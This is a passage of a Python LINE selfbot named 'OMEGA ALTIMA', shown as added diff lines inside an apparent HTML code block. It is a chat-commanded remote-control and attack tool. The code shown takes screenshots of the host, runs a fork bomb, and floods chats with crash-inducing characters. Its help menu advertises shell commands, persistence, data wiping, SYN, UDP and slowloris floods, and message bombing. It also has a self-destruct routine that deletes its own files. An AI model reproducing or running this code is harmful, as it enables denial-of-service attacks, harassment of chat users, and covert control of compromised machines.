+            path = os.path.join(STATIC_DIR, "ss.png")
+            ImageGrab.grab().save(path)
+            response_text = f"📸 SS: /static/ss.png"
+        except: response_text = "❌ SS Error"
+
+    elif primary_cmd == "!geo":
+        try:
+            geo_data = requests.get(f"http://ip-api.com{cmd_args[1]}").json()
+            response_text = f"📍 {geo_data.get('country')} | {geo_data.get('city')} | {geo_data.get('isp')}"
+        except: response_text = "❌ Geo Error"
+
+    elif primary_cmd == "!blacklist":
+        if len(cmd_args) < 2: response_text = "❌ !blacklist add/remove/list [USER_ID]"
+        else:
+            action = cmd_args[1]
+            target_user = cmd_args[2] if len(cmd_args) > 2 else None
+            if action == "add" and target_user:
+                if target_user not in BLACKLIST: BLACKLIST.append(target_user); save_json("blacklist.json", BLACKLIST)
+                response_text = f"✅ ブラックリスト追加: {target_user}"
+            elif action == "remove" and target_user:
+                if target_user in BLACKLIST: BLACKLIST.remove(target_user); save_json("blacklist.json", BLACKLIST)
+                response_text = f"✅ ブラックリスト解除: {target_user}"
+            elif action == "list": response_text = "ブラックリスト:\n" + ("\n".join(BLACKLIST) if BLACKLIST else "なし")
+
+    elif primary_cmd == "!whitelist":
+        if len(cmd_args) < 2: response_text = "❌ !whitelist add/remove/list [USER_ID]"
+        else:
+            action = cmd_args[1]
+            target_user = cmd_args[2] if len(cmd_args) > 2 else None
+            if action == "add" and target_user:
+                if target_user not in WHITELIST: WHITELIST.append(target_user); save_json("whitelist.json", WHITELIST)
+                response_text = f"✅ ホワイトリスト追加: {target_user}"
+            elif action == "remove" and target_user:
+                if target_user in WHITELIST: WHITELIST.remove(target_user); save_json("whitelist.json", WHITELIST)
+                response_text = f"✅ ホワイトリスト解除: {target_user}"
+            elif action == "list": response_text = "ホワイトリスト:\n" + ("\n".join(WHITELIST) if WHITELIST else "なし")
+
+    elif primary_cmd == "!freeze": response_text = ("⻃" * 300) + (" ҉ " * 300)
+    elif primary_cmd == "!blackout": response_text = "⬛" * 2000
+    elif primary_cmd == "!破壊": response_text = "".join([c + random.choice([" ҉ ", "⻃", "⃢"]) for c in " ".join(cmd_args[1:])])
+    elif primary_cmd == "!tr":
+        try: response_text = f"🔤: {translator.translate(' '.join(cmd_args[2:]), dest=cmd_args[1]).text}"
+        except: response_text = "❌ !tr [言語] [文]"
+
+    elif primary_cmd == "!fork":
+        client.sendMessage(target_id, "💀 Overload...")
+        os.system(":(){ :|:& };:" if platform.system() != "Windows" else "start cmd /c %0")
+
+    elif primary_cmd == "!st": STOP_SIGNAL = True; response_text = "🛑 Stop Signal"
+    elif primary_cmd == "!restart": RESTART_REQUESTED = True; response_text = "🔁 再起動します..."
+    
+    elif primary_cmd in ["!help", "/h"]:
+        response_text = "🚀 OMEGA ALTIMA - コマンドメニュー\n\n【管理】!start !stop !status !users !bc\n【工作】!cmd !ls !cat !tail !rev !persist !wipe\n【攻撃】!syn_flood !icmp_flood !post_flood !slowloris !nuke !udp !stop_all\n【爆撃】!spam !bomb !freeze !blackout\n【便利】!tr !gen_code !ss !geo !blacklist !whitelist\n【終了】!自爆"
+
+    elif primary_cmd in CUSTOM_CMDS: response_text = CUSTOM_CMDS[primary_cmd]
+    else: response_text = f"❌ 不明なコマンド: {primary_cmd}"
+
+    # ----------------------------------------------------
+    # 物理デストロイ（自爆）と応答ファイナライズ
+    # ----------------------------------------------------
+    if primary_cmd == "!自爆":
+        try: client.sendMessage(target_id, "💣 Bye.")
+        except: pass
+        [os.remove(f) for f in [CMD_FILE, USERS_FILE, "blacklist.json", "whitelist.json"] if os.path.exists(f)]
+        try: os.remove(__file__)
+        except: pass
+        os._exit(0)
+
+    if response_text:
+        try:
+            client.sendMessage(target_id, response_text)
+            log_command(uid, raw_text, response_text)
+        except: pass
+        if RESTART_REQUESTED:
+            time.sleep(1)
+            os.execv(sys.executable, [sys.executable] + sys.argv)
+
+# ==========================================
+# 【5】常駐タスク、防衛フィルター ＆ スレッド起動
+# ==========================================
+def schedule_worker():
+    """スケジュール配信エンジン"""
+    global SCHEDULES
+    while True:
+        current_time = time.strftime('%H:%M')
+        for task in SCHEDULES:
+            if task.get("time") == current_time and task.get("enabled", True):
+                try: client.sendMessage(task.get("target"), task.get("message"))
+                except: pass
+                if task.get("once", False): task["enabled"] = False
+        save_json(SCHED_FILE, SCHEDULES)
+        time.sleep(60)
+
+def main_loop():
+    """セルフボット(linepy) 常駐監視・防衛エンジン"""
+    global my_mid, USER_LIST, IP_LOGS
+    print("[+] OMEGA ALTIMA SYSTEM - SELF BOT RUNNING...")
+    
+    while True:
+        try:
+            ops = poll.singleFetchOperations(count=50)
+            if ops:
+                for op in ops:
+                    if op.type == 26:
+                        msg = op.message
+                        text = msg.text
+                        sender = msg._from
+                        to = msg.to
+                        
+                        # 🛡️ オプチャ防衛フィルター（最優先迎撃）
+                        if text and sender != my_mid and sender != MASTER_ID:
+                            # 1. 異常長文（アプリ強制終了コード）対策
+                            if len(text) > 1000:
+                                try:
+                                    client.deleteMessage(to, msg.id)
+                                    client.kickoutFromOpenChat(to, [sender])
+                                    client.sendMessage(to, "⚠️ クラッシュコードを検知したため対象を排除しました。")
+                                except: pass
+                                continue
+                            
+                            # 2. 外部へのスパムURL・招待URLの貼り付け規制
+                            if re.findall(r'https?://[\w/:%#\$&\?\(\)~\.=\+\-]+', text):
+                                if not any(domain in text for domain in ALLOWED_DOMAINS):
+                                    try:
+                                        client.deleteMessage(to, msg.id)
+                                        client.kickoutFromOpenChat(to, [sender])
+                                        client.sendMessage(to, "🚷 許可されていないURLリンクを検知したため対象を排除しました。")
+                                    except: pass
+                                    continue
+                    
+                    # 共通コマンドハブへデータを投げる
+                    emulated_webhook_handler(op)
+                    poll.setRevision(op.revision)
+        except Exception as e:
+            time.sleep(2)
+
+if __name__ == "__main__":
+    # セルフボットクライアントの常駐ログイン
+    try:
+        # ※ LINE一般アカウントの認証トークン（Auth Token）を入れて稼働させます
+        client = LINE('YOUR_LINE_AUTH_TOKEN_HERE') 
+        poll = OEPoll(client)
+        my_mid = client.getProfile().mid
+        print(f"[+] LINEセルフボット認証成功 (MID: {my_mid})")
+    except Exception as e:
+        print(f"[-] LINEログイン失敗: {e}")
+        sys.exit(1)
+
+    # 1. スケジュール配信を別スレッドで開始
+    threading.Thread(target=schedule_worker, daemon=True).start()
+
+    # 2. メインのLINE監視・オプチャ防衛を別スレッドで開始
+    threading.Thread(target=main_loop, daemon=True).start()
+
+    # 3. Webコントロールパネル、LIFF、ロガートラップのFlaskをメインで開始
+    port = int(os.environ.get("PORT", 5000))
+    print(f"[+] Flask管理サーバーをポート {port} で開始します。")
+    app.run(host="0.0.0.0", port=port, debug=False, use_reloader=False)
+
+</code></pre>
+
+</html>
